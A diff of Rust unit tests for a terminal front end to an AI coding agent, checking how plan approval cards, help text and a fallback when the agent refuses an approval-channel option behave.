+        use chela_transport::session_spool::plans::{plan_hash, PlanStep};
+        let _g = events::display_test_lock();
+        let step = |id: &str, title: &str| PlanStep {
+            id: id.into(),
+            title: title.into(),
+        };
+        let steps = [step("s1", "read the code"), step("s2", "run the tests")];
+        let hash = plan_hash("p1", &steps);
+        let proposed = json!({"type": "plan_proposed", "plan_id": "p1", "plan_hash": hash,
+            "steps": steps});
+        let ids = json!({"s1": "approve", "s2": "approve"});
+        for (c, field, want) in [
+            ('y', "decisions", ids),
+            ('n', "decision", json!("cancel")),
+            ('d', "decision", json!("cancel")),
+        ] {
+            let (mut app, mut out) = wired();
+            feed(&mut app, json!({"type": "turn_start", "turn": 1}));
+            feed(&mut app, proposed.clone());
+            let row =
+                |app: &mut App, text: &str| approval_card_tests::row_containing(app, 100, text);
+            row(&mut app, "s1: read the code");
+            row(&mut app, "s2: run the tests");
+            let keys = row(&mut app, "n/d deny");
+            assert!(
+                keys.contains("y allow") && !keys.contains("session"),
+                "{keys}"
+            );
+            assert!(!keys.contains("edit"), "{keys}");
+            press(&mut app, c, &mut out);
+            assert!(frames(&out).is_empty(), "a plan arms as every card does");
+            settle(&mut app);
+            for other in ['a', 'e'] {
+                press(&mut app, other, &mut out);
+            }
+            assert!(frames(&out).is_empty() && app.live.pending_approval.is_some());
+            press(&mut app, c, &mut out);
+            let sent = frames(&out);
+            assert_eq!((sent.len(), sent[0].0), (1, FrameKind::PlanDecision));
+            let answer = &sent[0].1;
+            assert_eq!(
+                (&answer["plan_id"], &answer["plan_hash"]),
+                (&json!("p1"), &json!(hash))
+            );
+            assert_eq!(answer[field], want);
+            let shapes = ["decision", "decisions"].map(|name| answer.get(name).is_some());
+            assert_ne!(shapes[0], shapes[1], "one shape: {answer}");
+            // Refused by chela: it waits on, so the card is back, still a plan.
+            feed(&mut app, rejected("t1", "action_mismatch"));
+            assert!(app.live.pending_approval.as_ref().unwrap().plan.is_some());
+            let resolved = json!({"type": "plan_resolved", "plan_id": "p1", "outcome": "timeout"});
+            feed(&mut app, resolved);
+            assert!(app.live.pending_approval.is_none());
+            assert!(text(&app).ends_with("plan timeout"), "{}", text(&app));
+        }
+        // A plan this screen cannot show in full can only be rejected.
+        for steps in [
+            json!([]),
+            json!("x"),
+            json!([{"id": "s1"}]),
+            json!([{"id": 1, "title": "t"}]),
+        ] {
+            let (mut app, mut out) = wired();
+            let mut bad = proposed.clone();
+            bad["steps"] = steps;
+            feed(&mut app, bad);
+            settle(&mut app);
+            press(&mut app, 'y', &mut out);
+            assert!(frames(&out).is_empty());
+            press(&mut app, 'n', &mut out);
+            assert_eq!(frames(&out)[0].1["decision"], "cancel");
+        }
+    }
+
+    /// B-L4: what the wired mode does not have is not offered.
+    #[test]
+    fn help_and_the_footer_name_only_what_works_here() {
+        let _g = events::display_test_lock();
+        for on in [true, false] {
+            let (mut app, mut out) = wired();
+            feed(&mut app, json!({"type": "turn_start", "turn": 1}));
+            if !on {
+                app.wire = None;
+            }
+            let foot = approval_card_tests::row_containing(&mut app, 160, "/help");
+            assert_eq!(foot.contains("alt+enter steer"), !on, "{foot}");
+            type_line(&mut app, "/help", &mut out);
+            let rows = text(&app);
+            assert_eq!(rows.contains("/orchestrate"), !on, "{rows}");
+            assert_eq!(rows.contains("answer on the card"), on, "{rows}");
+            assert!(rows.contains("ctrl+c") && rows.contains("/model"), "{rows}");
+        }
     }
 
     /// Only keys write: text of the model that looks like a frame is a row, not an answer.
@@ -11698,6 +12058,7 @@ mod wire_tests {
         press(&mut app, 'y', &mut Broken);
         assert!(app.live.pending_approval.is_some() && app.live.answered.is_none());
         assert_eq!(text(&app), "  ↳ bash allow — not sent: pipe gone");
+        settle(&mut app);
         press(&mut app, 'y', &mut out);
         let sent = frames(&out);
         assert_eq!(
@@ -11705,6 +12066,18 @@ mod wire_tests {
             (1, &json!(2)),
             "a number is used once"
         );
+    }
+
+    /// M25: an edit that could not be written comes back as a card.
+    #[test]
+    fn an_edit_that_cannot_be_written_comes_back_as_a_card() {
+        let _g = events::display_test_lock();
+        let (mut app, mut out) = asked();
+        press(&mut app, 'e', &mut out);
+        app.input.insert(&"x".repeat(70_000));
+        key(&mut app, KeyCode::Enter, KeyModifiers::NONE, &mut out);
+        assert!(frames(&out).is_empty() && text(&app).contains("too long"));
+        assert!(!app.live.pending_approval.as_ref().unwrap().editing);
     }
 
     /// D1: a command without a frame writes nothing, says so in one row and keeps the draft.
@@ -11766,6 +12139,21 @@ mod wire_tests {
             feed(&mut app, event);
             assert!(app.live.busy, "a turn runs");
         }
+        // A turn that ended is not running when a later line is refused.
+        let (mut app, mut out) = wired();
+        feed(&mut app, json!({"type": "turn_start", "turn": 1}));
+        feed(
+            &mut app,
+            json!({"type": "turn_end", "stop_reason": "end_turn"}),
+        );
+        type_line(&mut app, "next", &mut out);
+        assert!(app.live.busy);
+        feed(&mut app, rejected("t1", "queue_full"));
+        assert!(!app.live.busy);
+        // Blank lines are no prompt.
+        let (mut app, mut out) = wired();
+        type_line(&mut app, " \n ", &mut out);
+        assert!(frames(&out).is_empty() && !app.live.busy && app.pending.is_empty());
         let (mut app, mut out) = wired();
         type_line(&mut app, "/model opus", &mut out);
         assert!(!app.live.busy, "a model switch is no turn");
@@ -11794,7 +12182,7 @@ mod wire_tests {
         drain(&mut app, &rx, 80, None);
         assert!(app.unwire && !app.closed);
         let mode = Mode::Live(Vec::new());
-        unwire(&mut app, &mode, "chela did not accept it: refused");
+        unwire(&mut app, &mode, "chela did not start with it: refused");
         assert!(app.wire.is_none() && !app.unwire && app.awaiting_start.is_some());
         assert_eq!(app.input.text(), "draft");
         assert!(app.live.last_error_code.is_empty());
@@ -11802,7 +12190,7 @@ mod wire_tests {
         assert!(rows.contains("not run (chela restarted): first"), "{rows}");
         assert!(
             rows.ends_with(
-                "--answer-approvals is off for this session: chela did not accept it: refused"
+                "--answer-approvals is off for this session: chela did not start with it: refused"
             ),
             "{rows}"
         );
@@ -11861,8 +12249,75 @@ mod wire_tests {
             assert!(said[1].contains("--approval-channel --sandbox workspace-write"));
             assert!(said[1..].iter().all(|line| !line.contains(secret)));
             let why = refusal(child.unwrap());
-            assert_eq!(why, "chela did not accept it: channel refused");
+            assert_eq!(why, "chela did not start with it: channel refused");
         }
+        one_start_without_the_channel(&dir);
+    }
+
+    /// The whole start of `run` but the terminal: `setup` puts the channel into chela's arguments
+    /// and the wire into the app; the chela that refuses it is replaced once, by one without.
+    fn one_start_without_the_channel(dir: &std::path::Path) {
+        let bin = dir.join("refuses");
+        let script = "#!/bin/sh\necho \"$@\" >> \"$TUI_TEST_471_DIR/starts\"\ncase \"$*\" in *--approval-channel*) echo 'no channel' >&2; exit 10;; esac\necho '{\"type\":\"process_start\"}'\nread -r line\n";
+        exec_support::write_executable(&bin, script);
+        let bin = bin.to_str().unwrap();
+        let mode = Mode::Live(vec!["--model".into(), "m".into()]);
+        let wire = wire::Wire::new(Box::new(SessionKey::generate().unwrap()));
+        let first = setup(&mode, Some(Ok(wire)));
+        let (tx, mut rx) = mpsc::channel();
+        let mut child = spawn_source(&first.mode, bin, tx, first.wire.as_ref()).unwrap();
+        let mut app = first.app(Default::default());
+        assert!(app.wire.is_some() && app.pending.is_empty());
+        let mut wired = Vec::new();
+        sessions(
+            &mut app,
+            (&mode, bin),
+            &mut child,
+            &mut rx,
+            |app, rx, stdin| {
+                assert!(stdin.is_some());
+                wired.push(app.wire.is_some());
+                while !app.unwire && !app.live.started {
+                    let msg = rx.recv_timeout(Duration::from_secs(30)).unwrap();
+                    apply_msg(app, msg, 80);
+                }
+                Ok(())
+            },
+        )
+        .unwrap();
+        assert_eq!(wired, [true, false]);
+        assert!(app.wire.is_none() && app.live.started);
+        let why = "is off for this session: chela did not start with it: no channel";
+        assert!(text(&app).contains(why), "{}", text(&app));
+        let starts = std::fs::read_to_string(dir.join("starts")).unwrap();
+        let starts: Vec<_> = starts.lines().collect();
+        assert_eq!(starts.len(), 2);
+        assert!(starts[0].contains("--approval-channel --sandbox workspace-write --model m"));
+        assert!(starts[1].ends_with("--model m") && !starts[1].contains("--approval-channel"));
+        let (mut child, stdin, _) = child.unwrap();
+        drop(stdin);
+        child.wait().unwrap();
+    }
+
+    /// The system refused the key: chela starts as without the option, and one row says why.
+    #[test]
+    fn without_a_key_the_session_starts_as_without_the_option() {
+        let mode = Mode::Live(vec!["--model".into(), "m".into()]);
+        let refused = std::io::Error::other("no key");
+        let first = setup(&mode, Some(Err(refused)));
+        assert!(matches!(&first.mode, Mode::Live(args) if args[..] == ["--model", "m"]));
+        let app = first.app(Default::default());
+        assert!(app.wire.is_none());
+        assert_eq!(
+            text(&app)
+                .matches("is off for this session: no key")
+                .count(),
+            1
+        );
+        assert!(setup(&mode, None)
+            .app(Default::default())
+            .pending
+            .is_empty());
     }
 
     /// The option is chela-tui's own: found, never passed on, and not for a replay.
@@ -11879,6 +12334,9 @@ mod wire_tests {
         let rest = args(&["--interactive", "--model", "m"]);
         assert_eq!(plain::plain_args(&on, false), Some(rest));
         assert!(!plain::wants_answers(&args(&["--model", "m"])));
+        // After an option of chela it is chela's.
+        let later = args(&["--model", "m", "--answer-approvals"]);
+        assert!(!plain::wants_answers(&later));
         assert!(parse_args(args(&["--answer-approvals", "--replay", "f"])).is_err());
         assert!(HELP.contains("--answer-approvals") && HELP.contains("Linux only"));
     }
